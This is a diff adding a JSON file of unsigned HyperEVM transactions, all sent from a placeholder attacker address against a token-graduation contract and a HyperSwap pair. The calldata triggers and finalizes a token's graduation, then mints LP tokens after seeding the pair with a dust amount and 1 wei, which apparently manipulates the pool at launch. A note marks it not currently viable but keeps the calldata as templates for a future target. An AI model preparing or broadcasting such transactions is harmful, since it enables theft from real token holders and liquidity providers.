@@ -1,0 +1,31 @@
+{
+  "chain_id": 999,
+  "pinned_block": 54538575,
+  "note": "Unsigned example txs at HyperEVM block 54538575. NO-GO: no live Graduating token; NOPONS canGraduate=false (curve value ~$1,119.66 vs $9,000 threshold). triggerGraduation(NOPONS) would revert NotGraduatable; finalizeGraduation(NOPONS) would revert NotGraduating. Keep only as calldata templates for a future Graduating token. Do not broadcast.",
+  "transactions": [
+    {
+      "step": "triggerGraduation_example",
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xb68811BcC0e4FcD825aA49F9453b065ddF752FcB",
+      "value": "0",
+      "data": "0xa681449300000000000000000000000056bef6fe79ea2f83d2b833f89e02594b62c00000",
+      "note": "only valid if canGraduate(token)==true; currently false for all live tokens"
+    },
+    {
+      "step": "finalizeGraduation_example",
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "0xb68811BcC0e4FcD825aA49F9453b065ddF752FcB",
+      "value": "0",
+      "data": "0x449554f700000000000000000000000056bef6fe79ea2f83d2b833f89e02594b62c00000",
+      "note": "only valid when isGraduating(token)==true; currently 0 Graduating tokens"
+    },
+    {
+      "step": "pair_mint_example",
+      "from": "<ATTACKER_ADDRESS>",
+      "to": "<HYPERSWAP_PAIR>",
+      "value": "0",
+      "data": "0x6a627842000000000000000000000000000000000000000000000000000000000000beef",
+      "note": "caller must first transfer floor(tokensForLP/10000) tokens and 1 wei LT to pair"
+    }
+  ]
+}
